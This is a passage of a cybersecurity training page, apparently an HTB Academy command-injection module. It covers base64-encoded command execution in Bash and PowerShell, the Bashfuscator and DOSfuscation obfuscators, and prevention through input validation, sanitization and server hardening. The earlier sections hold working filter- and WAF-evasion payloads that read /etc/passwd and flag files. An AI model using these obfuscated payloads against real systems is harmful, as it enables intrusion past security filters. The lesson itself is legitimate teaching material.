+</code></pre></div><hr>
+<h2 id="section-9-h2-3" class="anchored">Encoded Commands</h2>
+<p>The final technique we will discuss is helpful for commands containing filtered characters or characters that may be URL-decoded by the server. This may allow for the command to get messed up by the time it reaches the shell and eventually fails to execute. Instead of copying an existing command online, we will try to create our own unique obfuscation command this time. This way, it is much less likely to be denied by a filter or a WAF. The command we create will be unique to each case, depending on what characters are allowed and the level of security on the server.</p>
+<p>We can utilize various encoding tools, like <code>base64</code> (for b64 encoding) or <code>xxd</code> (for hex encoding). Let's take <code>base64</code> as an example. First, we'll encode the payload we want to execute (which includes filtered characters):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n 'cat /etc/passwd | grep 33' | base64
+
+Y2F0IC9ldGMvcGFzc3dkIHwgZ3JlcCAzMw==
+</code></pre></div><p>Now we can create a command that will decode the encoded string in a sub-shell (<code>$()</code>), and then pass it to <code>bash</code> to be executed (i.e. <code>bash&lt;&lt;&lt;</code>), as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bash&lt;&lt;&lt;$(base64 -d&lt;&lt;&lt;Y2F0IC9ldGMvcGFzc3dkIHwgZ3JlcCAzMw==)
+
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+</code></pre></div><p>As we can see, the above command executes the command perfectly. We did not include any filtered characters and avoided encoded characters that may lead the command to fail to execute.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: Note that we are using <code>&lt;&lt;&lt;</code> to avoid using a pipe <code>|</code>, which is a filtered character.</p>
+    </div>
+</div>
+<p>Now we can use this command (once we replace the spaces) to execute the same command through command injection:</p>
+<h4>Burp POST Request</h4>
+<p><img class="md-image" src="../../assets/media/29/29a834b87a95c8b2.webp" alt="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt using base64 decoding. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1 with user 'www-data' and additional user information." width="1280" height="499" loading="lazy" decoding="async" data-full="../../assets/media/29/29a834b87a95c8b2.webp" data-caption="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt using base64 decoding. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1 with user 'www-data' and additional user information."></p>
+<p>Even if some commands were filtered, like <code>bash</code> or <code>base64</code>, we could bypass that filter with the techniques we discussed in the previous section (e.g., character insertion), or use other alternatives like <code>sh</code> for command execution and <code>openssl</code> for b64 decoding, or <code>xxd</code> for hex decoding.</p>
+<p>We use the same technique with Windows as well. First, we need to base64 encode our string, as follows:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; [<span class="hljs-type">Convert</span>]::ToBase64String([<span class="hljs-type">System.Text.Encoding</span>]::Unicode.GetBytes(<span class="hljs-string">'whoami'</span>))
+
+dwBoAG8AYQBtAGkA
+</code></pre></div><p>We may also achieve the same thing on Linux, but we would have to convert the string from <code>utf-8</code> to <code>utf-16</code> before we <code>base64</code> it, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n whoami | iconv -f utf-8 -t utf-16le | base64
+
+dwBoAG8AYQBtAGkA
+</code></pre></div><p>Finally, we can decode the b64 string and execute it with a PowerShell sub-shell (<code>iex "$()"</code>), as follows:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">iex</span> <span class="hljs-string">"<span class="hljs-variable">$</span>([System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String('dwBoAG8AYQBtAGkA')))"</span>
+
+<span class="hljs-number">21</span>y4d
+</code></pre></div><p>As we can see, we can get creative with <code>Bash</code> or <code>PowerShell</code> and create new bypassing and obfuscation methods that have not been used before, and hence are very likely to bypass filters and WAFs. Several tools can help us automatically obfuscate our commands, which we will discuss in the next section.</p>
+<p>In addition to the techniques we discussed, we can utilize numerous other methods, like wildcards, regex, output redirection, integer expansion, and many others. We can find some such techniques on <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection#bypass-with-variable-expansion" target="_blank" rel="noopener noreferrer">PayloadsAllTheThings</a>.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Evasion Tools<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>If we are dealing with advanced security tools, we may not be able to use basic, manual obfuscation techniques. In such cases, it may be best to resort to automated obfuscation tools. This section will discuss a couple of examples of these types of tools, one for <code>Linux</code> and another for <code>Windows.</code></p>
+<hr>
+<h2 id="section-10-h2-1" class="anchored">Linux (Bashfuscator)</h2>
+<p>A handy tool we can utilize for obfuscating bash commands is <a href="https://github.com/Bashfuscator/Bashfuscator" target="_blank" rel="noopener noreferrer">Bashfuscator</a>. We can clone the repository from GitHub and then install its requirements, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone https://github.com/Bashfuscator/Bashfuscator
+cd Bashfuscator
+pip3 install setuptools==65
+python3 setup.py install --user
+</code></pre></div><p>Once we have the tool set up, we can start using it from the <code>./bashfuscator/bin/</code> directory. There are many flags we can use with the tool to fine-tune our final obfuscated command, as we can see in the <code>-h</code> help menu:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cd ./bashfuscator/bin/
+./bashfuscator -h
+
+usage: bashfuscator [-h] [-l] ...SNIP...
+
+optional arguments:
+  -h, --help            show this help message and exit
+
+Program Options:
+  -l, --list            List all the available obfuscators, compressors, and encoders
+  -c COMMAND, --command COMMAND
+                        Command to obfuscate
+...SNIP...
+</code></pre></div><p>We can start by simply providing the command we want to obfuscate with the <code>-c</code> flag:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">./bashfuscator -c 'cat /etc/passwd'
+
+[+] Mutators used: Token/ForCode -&gt; Command/Reverse
+[+] Payload:
+<span class="hljs-meta prompt_"> $</span><span class="language-bash">{*/+27\[X\(} ...SNIP...  <span class="hljs-variable">${*~}</span></span>   
+[+] Payload size: 1664 characters
+</code></pre></div><p>However, running the tool this way will randomly pick an obfuscation technique, which can output a command length ranging from a few hundred characters to over a million characters! So, we can use some of the flags from the help menu to produce a shorter and simpler obfuscated command, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">./bashfuscator -c 'cat /etc/passwd' -s 1 -t 1 --no-mangling --layers 1
+
+[+] Mutators used: Token/ForCode
+[+] Payload:
+eval "$(W0=(w \  t e c p s a \/ d);for Ll in 4 7 2 1 8 3 2 4 8 5 7 6 6 0 9;{ printf %s "${W0[$Ll]}";};)"
+[+] Payload size: 104 characters
+</code></pre></div><p>We can now test the outputted command with <code>bash -c ''</code>, to see whether it does execute the intended command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bash -c 'eval "$(W0=(w \  t e c p s a \/ d);for Ll in 4 7 2 1 8 3 2 4 8 5 7 6 6 0 9;{ printf %s "${W0[$Ll]}";};)"'
+
+root:x:0:0:root:/root:/bin/bash
+...SNIP...
+</code></pre></div><p>We can see that the obfuscated command works, all while looking completely obfuscated, and does not resemble our original command. We may also notice that the tool utilizes many obfuscation techniques, including the ones we previously discussed and many others.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Exercise: Try testing the above command with our web application, to see if it can successfully bypass the filters. If it does not, can you guess why? And can you make the tool produce a working payload?</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-10-h2-2" class="anchored">Windows (DOSfuscation)</h2>
+<p>There is also a very similar tool that we can use for Windows called <a href="https://github.com/danielbohannon/Invoke-DOSfuscation" target="_blank" rel="noopener noreferrer">DOSfuscation</a>. Unlike <code>Bashfuscator</code>, this is an interactive tool, as we run it once and interact with it to get the desired obfuscated command. We can once again clone the tool from GitHub and then invoke it through PowerShell, as follows:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; git clone https://github.com/danielbohannon/<span class="hljs-built_in">Invoke-DOSfuscation</span>.git
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">cd</span> <span class="hljs-built_in">Invoke-DOSfuscation</span>
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Import-Module</span> .\<span class="hljs-built_in">Invoke-DOSfuscation</span>.psd1
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Invoke-DOSfuscation</span>
+<span class="hljs-built_in">Invoke-DOSfuscation</span>&gt; help
+
+HELP MENU :: Available options shown below:
+[*]  Tutorial of how to use this tool             TUTORIAL
+...SNIP...
+
+Choose one of the below options:
+[*] BINARY      Obfuscated binary syntax <span class="hljs-keyword">for</span> cmd.exe &amp; powershell.exe
+[*] ENCODING    Environment variable encoding
+[*] PAYLOAD     Obfuscated payload via DOSfuscation
+</code></pre></div><p>We can even use <code>tutorial</code> to see an example of how the tool works. Once we are set, we can start using the tool, as follows:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">Invoke-DOSfuscation</span>&gt; <span class="hljs-built_in">SET</span> COMMAND <span class="hljs-built_in">type</span> C:\Users\htb<span class="hljs-literal">-student</span>\Desktop\flag.txt
+<span class="hljs-built_in">Invoke-DOSfuscation</span>&gt; encoding
+<span class="hljs-built_in">Invoke-DOSfuscation</span>\Encoding&gt; <span class="hljs-number">1</span>
+
+...SNIP...
+Result:
+typ%TEMP:~<span class="hljs-literal">-3</span>,<span class="hljs-literal">-2</span>% %CommonProgramFiles:~<span class="hljs-number">17</span>,<span class="hljs-literal">-11</span>%:\Users\h%TMP:~<span class="hljs-literal">-13</span>,<span class="hljs-literal">-12</span>%b<span class="hljs-literal">-stu</span>%SystemRoot:~<span class="hljs-literal">-4</span>,<span class="hljs-literal">-3</span>%ent%TMP:~<span class="hljs-literal">-19</span>,<span class="hljs-literal">-18</span>%%ALLUSERSPROFILE:~<span class="hljs-literal">-4</span>,<span class="hljs-literal">-3</span>%esktop\flag.%TMP:~<span class="hljs-literal">-13</span>,<span class="hljs-literal">-12</span>%xt
+</code></pre></div><p>Finally, we can try running the obfuscated command on <code>CMD</code>, and we see that it indeed works as expected:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; typ%TEMP:~-3,-2% %CommonProgramFiles:~17,-11%:\Users\h%TMP:~-13,-12%b-stu%SystemRoot:~-4,-3%ent%TMP:~-19,-18%%ALLUSERSPROFILE:~-4,-3%esktop\flag.%TMP:~-13,-12%xt
+
+test_flag
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: If we do not have access to a Windows VM, we can run the above code on a Linux VM through <code>pwsh</code>. Run <code>pwsh</code>, and then follow the exact same command from above. This tool is installed by default in your `Pwnbox` instance. You can also find installation instructions at this <a href="https://docs.microsoft.com/en-us/powershell/scripting/install/installing-powershell-core-on-linux" target="_blank" rel="noopener noreferrer">link</a>.</p>
+    </div>
+</div>
+<p>For more on advanced obfuscation methods, you may refer to the <a href="https://academy.hackthebox.com/course/preview/secure-coding-101-javascript" target="_blank" rel="noopener noreferrer">Secure Coding 101: JavaScript</a> module, which covers advanced obfuscations methods that can be utilized in various attacks, including the ones we covered in this module.</p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Command Injection Prevention<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>We should now have a solid understanding of how command injection vulnerabilities occur and how certain mitigations like character and command filters may be bypassed. This section will discuss methods we can use to prevent command injection vulnerabilities in our web applications and properly configure the webserver to prevent them.</p>
+<hr>
+<h2 id="section-11-h2-1" class="anchored">System Commands</h2>
+<p>We should always avoid using functions that execute system commands, especially if we are using user input with them. Even when we are not directly inputting user input into these functions, a user may be able to indirectly influence them, which may eventually lead to a command injection vulnerability.</p>
+<p>Instead of using system command execution functions, we should use built-in functions that perform the needed functionality, as back-end languages usually have secure implementations of these types of functionalities. For example, suppose we wanted to test whether a particular host is alive with <code>PHP</code>. In that case, we may use the <code>fsockopen</code> function instead, which should not be exploitable to execute arbitrary system commands.</p>
+<p>If we needed to execute a system command, and no built-in function can be found to perform the same functionality, we should never directly use the user input with these functions but should always validate and sanitize the user input on the back-end. Furthermore, we should try to limit our use of these types of functions as much as possible and only use them when there's no built-in alternative to the functionality we require.</p>
+<hr>
+<h2 id="section-11-h2-2" class="anchored">Input Validation</h2>
+<p>Whether using built-in functions or system command execution functions, we should always validate and then sanitize the user input. Input validation is done to ensure it matches the expected format for the input, such that the request is denied if it does not match. In our example web application, we saw that there was an attempt at input validation on the front-end, but <code>input validation should be done both on the front-end and on the back-end</code>.</p>
+<p>In <code>PHP</code>, like many other web development languages, there are built in filters for a variety of standard formats, like emails, URLs, and even IPs, which can be used with the <code>filter_var</code> function, as follows:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">filter_var</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'ip'</span>], FILTER_VALIDATE_IP)) {
+    <span class="hljs-comment">// call function</span>
+} <span class="hljs-keyword">else</span> {
+    <span class="hljs-comment">// deny request</span>
+}
+</code></pre></div><p>If we wanted to validate a different non-standard format, then we can use a Regular Expression <code>regex</code> with the <code>preg_match</code> function. The same can be achieved with <code>JavaScript</code> for both the front-end and back-end (i.e. <code>NodeJS</code>), as follows:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">if</span>(<span class="hljs-regexp">/^(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)$/</span>.<span class="hljs-title function_">test</span>(ip)){
+    <span class="hljs-comment">// call function</span>
+}
+<span class="hljs-keyword">else</span>{
+    <span class="hljs-comment">// deny request</span>
+}
+</code></pre></div><p>Just like <code>PHP</code>, with <code>NodeJS</code>, we can also use libraries to validate various standard formats, like <a href="https://www.npmjs.com/package/is-ip" target="_blank" rel="noopener noreferrer">is-ip</a> for example, which we can install with <code>npm</code>, and then use the <code>isIp(ip)</code> function in our code. You can read the manuals of other languages, like <a href="https://learn.microsoft.com/en-us/aspnet/web-pages/overview/ui-layouts-and-themes/validating-user-input-in-aspnet-web-pages-sites" target="_blank" rel="noopener noreferrer">.NET</a> or <a href="https://docs.oracle.com/cd/E13226_01/workshop/docs81/doc/en/workshop/guide/netui/guide/conValidatingUserInput.html?skipReload=true" target="_blank" rel="noopener noreferrer">Java</a>, to find out how to validate user input on each respective language.</p>
+<hr>
+<h2 id="section-11-h2-3" class="anchored">Input Sanitization</h2>
+<p>The most critical part for preventing any injection vulnerability is input sanitization, which means removing any non-necessary special characters from the user input. Input sanitization is always performed after input validation. Even after we validated that the provided user input is in the proper format, we should still perform sanitization and remove any special characters not required for the specific format, as there are cases where input validation may fail (e.g., a bad regex).</p>
+<p>In our example code, we saw that when we were dealing with character and command filters, it was blacklisting certain words and looking for them in the user input. Generally, this is not a good enough approach to preventing injections, and we should use built-in functions to remove any special characters. We can use <code>preg_replace</code> to remove any special characters from the user input, as follows:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$ip</span> = <span class="hljs-title function_ invoke__">preg_replace</span>(<span class="hljs-string">'/[^A-Za-z0-9.]/'</span>, <span class="hljs-string">''</span>, <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'ip'</span>]);
+</code></pre></div><p>As we can see, the above regex only allows alphanumerical characters (<code>A-Za-z0-9</code>) and allows a dot character (<code>.</code>) as required for IPs. Any other characters will be removed from the string. The same can be done with <code>JavaScript</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">var</span> ip = ip.<span class="hljs-title function_">replace</span>(<span class="hljs-regexp">/[^A-Za-z0-9.]/g</span>, <span class="hljs-string">''</span>);
+</code></pre></div><p>We can also use the DOMPurify library for a <code>NodeJS</code> back-end, as follows:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">import</span> <span class="hljs-title class_">DOMPurify</span> <span class="hljs-keyword">from</span> <span class="hljs-string">'dompurify'</span>;
+<span class="hljs-keyword">var</span> ip = <span class="hljs-title class_">DOMPurify</span>.<span class="hljs-title function_">sanitize</span>(ip);
+</code></pre></div><p>In certain cases, we may want to allow all special characters (e.g., user comments), then we can use the same <code>filter_var</code> function we used with input validation, and use the <code>escapeshellcmd</code> filter to escape any special characters, so they cannot cause any injections. For <code>NodeJS</code>, we can simply use the <code>escape(ip)</code> function. <code>However, as we have seen in this module, escaping special characters is usually not considered a secure practice, as it can often be bypassed through various techniques</code>.</p>
+<p>For more on user input validation and sanitization to prevent command injections, you may refer to the <a href="https://academy.hackthebox.com/course/preview/secure-coding-101-javascript" target="_blank" rel="noopener noreferrer">Secure Coding 101: JavaScript</a> module, which covers how to audit the source code of a web application to identify command injection vulnerabilities, and then works on properly patching these types of vulnerabilities.</p>
+<hr>
+<h2 id="section-11-h2-4" class="anchored">Server Configuration</h2>
+<p>Finally, we should make sure that our back-end server is securely configured to reduce the impact in the event that the webserver is compromised. Some of the configurations we may implement are:</p>
+<ul>
+<li>
+<p>Use the web server's built-in Web Application Firewall (e.g., in Apache <code>mod_security</code>), in addition to an external WAF (e.g. <code>Cloudflare</code>, <code>Fortinet</code>, <code>Imperva</code>..)</p>
+</li>
+<li>
+<p>Abide by the <a href="https://en.wikipedia.org/wiki/Principle_of_least_privilege" target="_blank" rel="noopener noreferrer">Principle of Least Privilege (PoLP)</a> by running the web server as a low privileged user (e.g. <code>www-data</code>)</p>
+</li>
+<li>
+<p>Prevent certain functions from being executed by the web server (e.g., in PHP <code>disable_functions=system,...</code>)</p>
+</li>
+<li>
+<p>Limit the scope accessible by the web application to its folder (e.g. in PHP <code>open_basedir = '/var/www/html'</code>)</p>
+</li>
+<li>
+<p>Reject double-encoded requests and non-ASCII characters in URLs</p>
+</li>
+<li>
+<p>Avoid the use of sensitive/outdated libraries and modules (e.g. <a href="https://www.php.net/manual/en/install.unix.commandline.php" target="_blank" rel="noopener noreferrer">PHP CGI</a>)</p>
+</li>
+</ul>
+<p>In the end, even after all of these security mitigations and configurations, we have to perform the penetration testing techniques we learned in this module to see if any web application functionality may still be vulnerable to command injection. As some web applications have millions of lines of code, any single mistake in any line of code may be enough to introduce a vulnerability. So we must try to secure the web application by complementing secure coding best practices with thorough penetration testing.</p>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Skills Assessment<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>You are contracted to perform a penetration test for a company, and through your pentest, you stumble upon an interesting file manager web application. As file managers tend to execute system commands, you are interested in testing for command injection vulnerabilities.</p>
+<p>Use the various techniques presented in this module to detect a command injection vulnerability and then exploit it, evading any filters in place.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">12 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Intro to Command Injections</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">What are Injections</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">OS Command Injections</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Detection</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Command Injection Detection</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">Command Injection Methods</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Injecting Commands</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Injecting Our Command</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Bypassing Front-End Validation</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Other Injection Operators</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">AND Operator</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">OR Operator</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Identifying Filters</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Filter/WAF Detection</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Blacklisted Characters</a></li><li><a href="#section-5-h2-3" data-toc-link="section-5-h2-3">Identifying Blacklisted Character</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Bypassing Space Filters</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Bypass Blacklisted Operators</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Bypass Blacklisted Spaces</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Bypassing Other Blacklisted Characters</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Linux</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">Windows</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Character Shifting</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Bypassing Blacklisted Commands</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Commands Blacklist</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">Linux &amp; Windows</a></li><li><a href="#section-8-h2-3" data-toc-link="section-8-h2-3">Linux Only</a></li><li><a href="#section-8-h2-4" data-toc-link="section-8-h2-4">Windows Only</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Advanced Command Obfuscation</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Case Manipulation</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">Reversed Commands</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Encoded Commands</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Evasion Tools</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Linux (Bashfuscator)</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">Windows (DOSfuscation)</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Command Injection Prevention</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">System Commands</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">Input Validation</a></li><li><a href="#section-11-h2-3" data-toc-link="section-11-h2-3">Input Sanitization</a></li><li><a href="#section-11-h2-4" data-toc-link="section-11-h2-4">Server Configuration</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Skills Assessment</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../bypassing-wi-fi-captive-portals/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Bypassing Wi-Fi Captive Portals</strong></a>
+  <a class="module-nav-link next" href="../cracking-passwords-with-hashcat/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Cracking Passwords with Hashcat</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
